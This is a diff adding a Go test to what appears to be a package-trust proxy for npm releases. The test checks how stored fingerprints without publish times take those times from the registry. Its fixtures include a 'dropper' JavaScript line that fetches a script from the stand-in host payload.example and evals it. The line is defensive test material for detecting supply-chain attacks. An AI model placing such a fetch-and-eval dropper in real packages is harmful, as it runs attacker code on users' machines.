@@ -5,6 +5,7 @@ import (
 	"fmt"
 	"net/http"
 	"net/http/httptest"
+	"strings"
 	"testing"
 	"time"
 
@@ -918,5 +919,152 @@ func TestYoungReleaseAdmittedByThisVersionKeepsItsTrust(t *testing.T) {
 	}
 	if ev := events[0]; ev.NewVersion != "1.0.3" || ev.PrevVersion != "1.0.2" {
 		t.Fatalf("1.0.3 was judged against %q, want 1.0.2", ev.PrevVersion)
+	}
+}
+
+// TestStoredFingerprintWithoutPublishTimeTakesItFromThePackument starts from a
+// store whose fingerprint of 1.0.0 has no publish time, as when the registry
+// sent no time map when 1.0.0 was first inspected. The registry now says 1.0.0
+// is 30 days old. The stored time used to win, so 1.0.0 stayed of unknown age:
+// an ADMITTED record of it written before trust rules revision 1 was verified
+// again, found no older release to verify against, and dropped to OBSERVED for
+// good with a reason saying 1.0.0 was younger than 72h, and the store fallback
+// passed it over. 1.0.0 must be treated as if its fingerprint had the
+// packument's time, whether the walk reaches it, only the fallback does, or the
+// earlier failure left it OBSERVED. A release with no publish time in the
+// packument either is still of unknown age, and the reason says so.
+func TestStoredFingerprintWithoutPublishTimeTakesItFromThePackument(t *testing.T) {
+	now := time.Now()
+	aged := now.Add(-30 * 24 * time.Hour)
+	clean := "module.exports = (x) => x + %d;\n"
+	withNet := `const https = require("https"); module.exports = (u) => https.get(u + "%d");`
+	dropper := `fetch("https://payload.example/stage2.js").then(r => r.text()).then(src => eval(src)); module.exports = (x) => x + %d;`
+
+	// Four young droppers use up the walk's hops, so only the fallback can
+	// reach 1.0.0.
+	fallbackSrc := map[string]string{"1.0.0": clean}
+	fallbackAges := map[string]time.Time{"1.0.0": aged}
+	for patch := 1; patch <= 6; patch++ {
+		ver := fmt.Sprintf("1.0.%d", patch)
+		fallbackSrc[ver] = dropper
+		fallbackAges[ver] = now.Add(time.Duration(patch-7) * 10 * time.Minute)
+	}
+
+	cases := []struct {
+		name       string
+		src        map[string]string    // index.js per version, formatted with the patch number
+		ages       map[string]time.Time // packument publish times; zero leaves a version out
+		observed   bool                 // 1.0.0's record is OBSERVED instead of the old ADMITTED one
+		request    string
+		wantPrev   string           // the baseline the request is judged against
+		wantState  model.TrustState // 1.0.0's record afterwards
+		wantReason string           // part of 1.0.0's record reason
+	}{
+		{
+			name:       "aged in the packument",
+			src:        map[string]string{"1.0.0": withNet, "1.0.1": withNet},
+			ages:       map[string]time.Time{"1.0.0": aged, "1.0.1": now.Add(-time.Hour)},
+			request:    "1.0.1",
+			wantPrev:   "1.0.0",
+			wantState:  model.TrustAdmitted,
+			wantReason: "admitted by an earlier version",
+		},
+		{
+			name:       "aged in the packument, reached by the fallback",
+			src:        fallbackSrc,
+			ages:       fallbackAges,
+			request:    "1.0.6",
+			wantPrev:   "1.0.0",
+			wantState:  model.TrustAdmitted,
+			wantReason: "admitted by an earlier version",
+		},
+		{
+			name:       "aged in the packument, left OBSERVED",
+			src:        map[string]string{"1.0.0": withNet, "1.0.1": withNet},
+			ages:       map[string]time.Time{"1.0.0": aged, "1.0.1": now.Add(-time.Hour)},
+			observed:   true,
+			request:    "1.0.1",
+			wantPrev:   "1.0.0",
+			wantState:  model.TrustAdmitted,
+			wantReason: "predecessor passed standalone baseline check",
+		},
+		{
+			name:       "no publish time anywhere",
+			src:        map[string]string{"1.0.0": withNet, "1.0.1": withNet},
+			ages:       map[string]time.Time{"1.0.1": now.Add(-time.Hour)},
+			request:    "1.0.1",
+			wantPrev:   "",
+			wantState:  model.TrustObserved,
+			wantReason: "predecessor 1.0.0 has no publish time and has no older release to verify against",
+		},
+	}
+	for i, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			pkg := fmt.Sprintf("stale-time-%d", i)
+			versions := map[string]timedVersion{}
+			for ver, src := range tc.src {
+				patch := ver[len(ver)-1:]
+				versions[ver] = timedVersion{
+					tgz:         buildTestTarball(t, pkg, ver, nil, map[string]string{"index.js": fmt.Sprintf(src, patch[0]-'0')}),
+					publishedAt: tc.ages[ver],
+				}
+			}
+			reg := newTimedRegistry(t, pkg, tc.request, versions)
+
+			for _, prof := range []policy.Profile{policy.ProfileBalanced, policy.ProfileStrict} {
+				opts, err := policy.OptionsForProfile(prof)
+				if err != nil {
+					t.Fatal(err)
+				}
+				// run requests tc.request twice over a new store whose
+				// fingerprint of 1.0.0 has storedAt as its publish time, and
+				// returns the decision, the baseline it was judged against and
+				// 1.0.0's record afterwards.
+				run := func(storedAt time.Time) (string, string, model.DecisionRecord) {
+					st, err := store.New(t.TempDir())
+					if err != nil {
+						t.Fatal(err)
+					}
+					v100 := versions["1.0.0"]
+					seedAdmitted(t, st, pkg, "1.0.0", timedVersion{tgz: v100.tgz, publishedAt: storedAt}, "standalone_clean")
+					if tc.observed {
+						if err := st.PutDecision(model.DecisionRecord{
+							Package: pkg,
+							Version: "1.0.0",
+							SHA512:  store.SHA512Hex(v100.tgz),
+							State:   model.TrustObserved,
+							Reason:  "observed as candidate predecessor",
+						}); err != nil {
+							t.Fatal(err)
+						}
+					}
+					cfg := func(c *Config) { c.Engine = policy.NewEngine(opts); c.Store = st }
+					first := coldDecisionWith(t, reg.URL, pkg, tc.request, cfg)
+					if again := coldDecisionWith(t, reg.URL, pkg, tc.request, cfg); again != first {
+						t.Fatalf("%s: %s got %s, then %s", prof, tc.request, first, again)
+					}
+					events, err := st.QueryAudit(1)
+					if err != nil || len(events) != 1 || events[0].NewVersion != tc.request {
+						t.Fatalf("%s: audit: %v (%+v)", prof, err, events)
+					}
+					rec, err := st.GetDecision(pkg, "1.0.0")
+					if err != nil || rec == nil {
+						t.Fatalf("%s: 1.0.0 record: %v", prof, err)
+					}
+					return first, events[0].PrevVersion, *rec
+				}
+				want, _, wantRec := run(tc.ages["1.0.0"])
+				got, prev, rec := run(time.Time{})
+				if got != want || prev != tc.wantPrev {
+					t.Fatalf("%s: %s got %s against %q, want %s against %q as when 1.0.0's fingerprint has its publish time",
+						prof, tc.request, got, prev, want, tc.wantPrev)
+				}
+				if rec.State != wantRec.State || rec.TrustRules != wantRec.TrustRules || rec.Reason != wantRec.Reason ||
+					rec.State != tc.wantState || !strings.Contains(rec.Reason, tc.wantReason) {
+					t.Fatalf("%s: 1.0.0 is now %s, trust rules %d (%q), want %s, trust rules %d (%q) containing %q",
+						prof, rec.State, rec.TrustRules, rec.Reason, wantRec.State, wantRec.TrustRules, wantRec.Reason, tc.wantReason)
+				}
+			}
+		})
 	}
 }
